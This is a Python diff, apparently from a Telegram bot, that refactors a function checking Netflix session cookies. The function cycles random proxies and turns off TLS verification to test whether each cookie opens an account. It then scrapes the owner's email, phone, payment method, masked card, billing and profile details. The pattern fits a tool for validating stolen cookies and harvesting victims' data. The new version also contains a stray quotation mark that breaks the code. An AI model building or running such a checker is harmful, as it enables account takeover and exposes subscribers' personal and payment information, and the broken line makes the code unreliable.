@@ -493,162 +493,158 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
     if not proxies_list:
         attempts = 1
 
-    while attempts < max_attempts:
-        proxy = get_random_proxy() if proxies_list else None
-        
-        try:
-            r = session.get(urls[0], headers=headers, timeout=timeout_s, allow_redirects=True, verify=False, proxies=proxy)
-            if r.status_code == 200 and "Account" in (r.text or ""):
-                resp = r
-                txt = r.text or ""
-                break
-        except Exception:
-            pass
+    try:
+        while attempts < max_attempts:
+            proxy = get_random_proxy() if proxies_list else None
             
-        # Si no funcionó la primera URL, probamos las otras o cambiamos proxy
-        if not resp:
-             try:
-                 r = session.get(urls[1], headers=headers, timeout=timeout_s, allow_redirects=True, verify=False, proxies=proxy)
-                 if r.status_code == 200 and "Account" in (r.text or ""):
-                     resp = r
-                     txt = r.text or ""
-                     break
-             except:
-                 pass
-                 
-        if not resp:
+            # Intentamos la primera URL
             try:
-                r = session.get(urls[2], headers=headers, timeout=timeout_s, allow_redirects=True, verify=False, proxies=proxy)
+                r = session.get(urls[0], headers=headers, timeout=timeout_s, allow_redirects=True, verify=False, proxies=proxy)
                 if r.status_code == 200 and "Account" in (r.text or ""):
                     resp = r
                     txt = r.text or ""
                     break
-            except:
+            except Exception:
                 pass
                 
-        attempts += 1
-        if attempts >= max_attempts:
-            break
+            # Si no funcionó, intentamos las otras URLs
+            if not resp:
+                for url in urls[1:]:
+                    try:
+                        r = session.get(url, headers=headers, timeout=timeout_s, allow_redirects=True, verify=False, proxies=proxy)
+                        if r.status_code == 200 and "Account" in (r.text or ""):
+                            resp = r
+                            txt = r.text or ""
+                            break
+                    except Exception:
+                        pass
+            
+            if resp:
+                break
+                
+            attempts += 1
+            if attempts >= max_attempts:
+                break
 
-    if not resp or resp.status_code != 200:
-        return {"ok": False, "reason": f"HTTP {resp.status_code if resp else 'error'}"}
+        if not resp or resp.status_code != 200:
+            return {"ok": False, "reason": f"HTTP {resp.status_code if resp else 'error'}"}
 
-    if ("login" in (resp.url or "").lower()) or ("signin" in (resp.url or "").lower()):
-        return {"ok": False, "reason": "Redirected to login"}
+        if ("login" in (resp.url or "").lower()) or ("signin" in (resp.url or "").lower()):
+            return {"ok": False, "reason": "Redirected to login"}
 
-    def find(pattern: str) -> Optional[str]:
-        m = re.search(pattern, txt)
-        return decode_text(m.group(1)) if m else None
+        def find(pattern: str) -> Optional[str]:
+            m = re.search(pattern, txt)
+            return decode_text(m.group(1)) if m else None
 
-    name = find(r'"accountOwnerName"\s*:\s*"([^"]+)"') or find(r'"firstName"\s*:\s*"([^"]+)"')
-    plan_raw = find(r'localizedPlanName.{1,50}?value":"([^"]+)"') or find(r'"planName"\s*:\s*"([^"]+)"')
-    plan = plan_raw or None
-    country = (
-        find(r'"countryOfSignup"\s*:\s*"([^"]+)"')
-        or find(r'"countryCode"\s*:\s*"([^"]+)"')
-        or find(r'"currentCountry"\s*:\s*"([^"]+)"')
-    )
-    email = (
-        find(r'"emailAddress"\s*:\s*"([^"]+)"')
-        or find(r'"email"\s*:\s*"([^"]+)"')
-        or find(r'"loginId"\s*:\s*"([^"]+)"')
-    )
-    member_since = find(r'"memberSince":"([^"]+)"')
-    next_billing = (
-        find(r'"nextBillingDate":\{[^}]*"date":"([^T"]+)"')
-        or find(r'"nextBilling"[^}]*"value":"([^"]+)"')
-    )
-    plan_price = (
-        find(r'"planPrice":\{"fieldType":"String","value":"([^"]+)"')
-        or find(r'"formattedPlanPrice"\s*:\s*"([^"]+)"')
-    )
-    payment = (
-        find(r'"paymentMethod":\{"fieldType":"String","value":"([^"]+)"')
-        or find(r'"paymentMethodType"\s*:\s*"([^"]+)"')
-    )
-    card = (
-        find(r'"paymentCardDisplayString"\s*:\s*"([^"]+)"')
-        or find(r'"displayText"\s*:\s*"([^"]+)"')
-    )
-    phone = (
-        find(r'"phoneNumberDigits":\{[^}]*"value":"([^"]+)"')
-        or find(r'"phoneNumber"\s*:\s*"([^"]+)"')
-    )
-    phone_ver = "Yes" if re.search(r'"isVerified":true', txt) else "No" if re.search(r'"isVerified":false', txt) else None
-    quality = (
-        find(r'"videoQuality":\{"fieldType":"String","value":"([^"]+)"')
-        or find(r'"maxVideoQuality"\s*:\s*"([^"]+)"')
-    )
-    streams = (
-        find(r'"maxStreams":\{"fieldType":"Numeric","value":([0-9]+)')
-        or find(r'"maxStreams"\s*:\s*"?([0-9]+)"?')
-    )
-    hold = "Yes" if re.search(r'"isUserOnHold":true', txt) else "No" if re.search(r'"isUserOnHold":false', txt) else None
-    extra = "Yes" if re.search(r'"showExtraMemberSection":\{"fieldType":"Boolean","value":true', txt) else "No" if re.search(r'"showExtraMemberSection"', txt) else None
-    email_ver = "Yes" if re.search(r'"emailVerified"\s*:\s*true', txt) else "No" if re.search(r'"emailVerified"\s*:\s*false', txt) else None
-    guid = find(r'"userGuid":\s*"([^"]+)"') or find(r'"ownerGuid":\s*"([^"]+)"')
+        name = find(r'"accountOwnerName"\s*:\s*"([^"]+)"') or find(r'"firstName"\s*:\s*"([^"]+)"')
+        plan_raw = find(r'localizedPlanName.{1,50}?value":"([^"]+)"') or find(r'"planName"\s*:\s*"([^"]+)"')
+        plan = plan_raw or None
+        country = (
+            find(r'"countryOfSignup"\s*:\s*"([^"]+)"')
+            or find(r'"countryCode"\s*:\s*"([^"]+)"')
+            or find(r'"currentCountry"\s*:\s*"([^"]+)"')
+        )
+        email = (
+            find(r'"emailAddress"\s*:\s*"([^"]+)"')
+            or find(r'"email"\s*:\s*"([^"]+)"')
+            or find(r'"loginId"\s*:\s*"([^"]+)"')
+        )
+        member_since = find(r'"memberSince":"([^"]+)"')
+        next_billing = (
+            find(r'"nextBillingDate":\{[^}]*"date":"([^T"]+)"')
+            or find(r'"nextBilling"[^}]*"value":"([^"]+)"')
+        )
+        plan_price = (
+            find(r'"planPrice":\{"fieldType":"String","value":"([^"]+)"')
+            or find(r'"formattedPlanPrice"\s*:\s*"([^"]+)"')
+        )
+        payment = (
+            find(r'"paymentMethod":\{"fieldType":"String","value":"([^"]+)"')
+            or find(r'"paymentMethodType"\s*:\s*"([^"]+)"')
+        )
+        card = (
+            find(r'"paymentCardDisplayString"\s*:\s*"([^"]+)"')
+            or find(r'"displayText"\s*:\s*"([^"]+)"')
+        )
+        phone = (
+            find(r'"phoneNumberDigits":\{[^}]*"value":"([^"]+)"')
+            or find(r'"phoneNumber"\s*:\s*"([^"]+)"')
+        )
+        phone_ver = "Yes" if re.search(r'"isVerified":true', txt) else "No" if re.search(r'"isVerified":false', txt) else None
+        quality = (
+            find(r'"videoQuality":\{"fieldType":"String","value":"([^"]+)"')
+            or find(r'"maxVideoQuality"\s*:\s*"([^"]+)"')
+        )
+        streams = (
+            find(r'"maxStreams":\{"fieldType":"Numeric","value":([0-9]+)')
+            or find(r'"maxStreams"\s*:\s*"?([0-9]+)"?')
+        )
+        hold = "Yes" if re.search(r'"isUserOnHold":true', txt) else "No" if re.search(r'"isUserOnHold":false', txt) else None
+        extra = "Yes" if re.search(r'"showExtraMemberSection":\{"fieldType":"Boolean","value":true', txt) else "No" if re.search(r'"showExtraMemberSection"', txt) else None
+        email_ver = "Yes" if re.search(r'"emailVerified"\s*:\s*true', txt) else "No" if re.search(r'"emailVerified"\s*:\s*false', txt) else None
+        guid = find(r'"userGuid":\s*"([^"]+)"') or find(r'"ownerGuid":\s*"([^"]+)"")
 
-    status_match = re.search(r'"membershipStatus":\s*"([^"]+)"', txt)
-    ms = status_match.group(1) if status_match else None
+        status_match = re.search(r'"membershipStatus":\s*"([^"]+)"', txt)
+        ms = status_match.group(1) if status_match else None
 
-    is_prem = ms == "CURRENT_MEMBER" if ms else bool(plan and "free" not in str(plan).lower())
-    has_account = ("Account" in txt)
-    if not has_account:
-        return {"ok": False, "reason": "No account data found"}
+        is_prem = ms == "CURRENT_MEMBER" if ms else bool(plan and "free" not in str(plan).lower())
+        has_account = ("Account" in txt)
+        if not has_account:
+            return {"ok": False, "reason": "No account data found"}
 
-    profiles: list = []
-    try:
-        # También rotamos proxy para obtener perfiles
-        proxy_prof = get_random_proxy() if proxies_list else None
-        rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False, proxies=proxy_prof)
-        if rp.status_code == 200:
-            profiles = re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
-            if not profiles:
-                profiles = re.findall(r'"displayName"\s*:\s*"([^"]+)"', rp.text or "")
-            if not profiles:
-                profiles = re.findall(r'"name"\s*:\s*"([^"]+)"', rp.text or "")
-    except Exception:
-        pass
+        profiles: list = []
+        try:
+            # También rotamos proxy para obtener perfiles
+            proxy_prof = get_random_proxy() if proxies_list else None
+            rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False, proxies=proxy_prof)
+            if rp.status_code == 200:
+                profiles = re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
+                if not profiles:
+                    profiles = re.findall(r'"displayName"\s*:\s*"([^"]+)"', rp.text or "")
+                if not profiles:
+                    profiles = re.findall(r'"name"\s*:\s*"([^"]+)"', rp.text or "")
+        except Exception:
+            pass
 
-    def decode_profile_name(name):
-       try:
-          name = codecs.decode(name, "unicode_escape")
-       except Exception:
-          pass
-       return html.unescape(name)
+        def decode_profile_name(name):
+           try:
+              name = codecs.decode(name, "unicode_escape")
+           except Exception:
+              pass
+           return html.unescape(name)
 
-    profiles_str = (
-      ", ".join(decode_profile_name(_scrub_text(p)) for p in profiles)
-      if profiles else None
-   )
+        profiles_str = (
+          ", ".join(decode_profile_name(_scrub_text(p)) for p in profiles)
+          if profiles else None
+       )
 
-    return {
-        "ok": True,
-        "premium": str(is_prem),
-        "name": name or "Unknown",
-        "country": country or "Unknown",
-        "plan": plan or "Unknown",
-        "plan_price": plan_price or "Unknown",
-        "member_since": member_since or "Unknown",
-        "next_billing": next_billing or "Unknown",
-        "payment_method": payment or "Unknown",
-        "masked_card": card or "Unknown",
-        "phone": phone or "Unknown",
-        "phone_verified": phone_ver or "Unknown",
-        "video_quality": quality or "Unknown",
-        "max_streams": streams or "Unknown",
-        "on_payment_hold": hold or "Unknown",
-        "extra_member": extra or "Unknown",
-        "email_verified": email_ver or "Unknown",
-        "email": email or "Unknown",
-        "profiles": profiles_str or "Unknown",
-        "user_guid": guid or "Unknown",
-        "membership_status": ms or "Unknown",
-    }
+        return {
+            "ok": True,
+            "premium": str(is_prem),
+            "name": name or "Unknown",
+            "country": country or "Unknown",
+            "plan": plan or "Unknown",
+            "plan_price": plan_price or "Unknown",
+            "member_since": member_since or "Unknown",
+            "next_billing": next_billing or "Unknown",
+            "payment_method": payment or "Unknown",
+            "masked_card": card or "Unknown",
+            "phone": phone or "Unknown",
+            "phone_verified": phone_ver or "Unknown",
+            "video_quality": quality or "Unknown",
+            "max_streams": streams or "Unknown",
+            "on_payment_hold": hold or "Unknown",
+            "extra_member": extra or "Unknown",
+            "email_verified": email_ver or "Unknown",
+            "email": email or "Unknown",
+            "profiles": profiles_str or "Unknown",
+            "user_guid": guid or "Unknown",
+            "membership_status": ms or "Unknown",
+        }
+        
     except Exception as e:
         logger.error(f"Error checking netflix cookie: {e}")
         return {"ok": False, "reason": str(e)}
-
 
 async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     keyboard = [
